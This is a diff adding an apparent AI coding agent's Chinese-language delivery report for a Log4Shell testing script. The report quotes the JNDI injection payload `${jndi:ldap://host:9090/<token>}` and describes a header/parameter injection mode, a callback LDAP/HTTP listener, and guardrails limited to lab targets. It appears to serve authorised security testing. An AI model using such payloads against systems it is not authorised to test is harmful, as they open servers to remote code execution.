@@ -1,0 +1,10 @@
+Plugin "ui-ux-pro-max" is enabled in project settings but isn't installed — run `claude plugin install ui-ux-pro-max@ui-ux-pro-max-skill --scope project`
+[claude-code:unrecognized_model] {"model":"deepseek-v4.1-flash-eco[1m]","query_source":"sdk"}
+**交付完成** — `/root/Desktop/offsec-skill/runs/t05/`
+
+- `log4shell.py`（839 行，纯标准库）：`${jndi:ldap://host:9090/<token>}` 注入，`--vector header`（`--header-name` 可重复）或 `--vector param`（GET/POST、自动 URL 编码）；`--dry-run` 打印 scope/载荷/监听计划 + 完整原始请求且**不开任何 socket**；9090 上单端口双协议监听器（HTTP + 最小 BER/LDAP），打印 `[cb #N] …` 并标 `^ token match`，可选 `--save-callbacks` JSONL。
+- 护栏：私有/回环目标白名单（`--allow-public` 才放行外网）、注入前只读 preflight（不携带载荷）、`--stop-after`/`--min-interval` 限速、`--no-listen`/`--listen-only`、SIGINT 干净退出；监听器只回空 BindResponse/SearchResultDone，从不投递字节码（`.class` 拉取仅标记）。
+- 验证已跑通：`demo/mock 2.14.1` 服务器 + `demo/selftest.sh` → header 与 param（lower 混淆、POST）两次均 `LDAP bind msgid=1 strings=['t05-…']` + token match，`verdict: VULNERABLE`，退出码 0；dry-run 确认零发包；listen-only 正确区分 HTTP/LDAP/裸 TCP，外网目标被 scope guard 拦下（rc=5）。完整输出见 `demo/transcript.txt`。
+- 用法详见 `README.md`（选项表、协议判定表、退出码）。
+
+一处 caveat：脚本默认监听 `127.0.0.1:9090`；跨机实验室需 `--callback-host <本机可达 IP>`（绑定会自动切到 `0.0.0.0`，轮次保持短）。假设运行在隔离 VM/授权范围内。
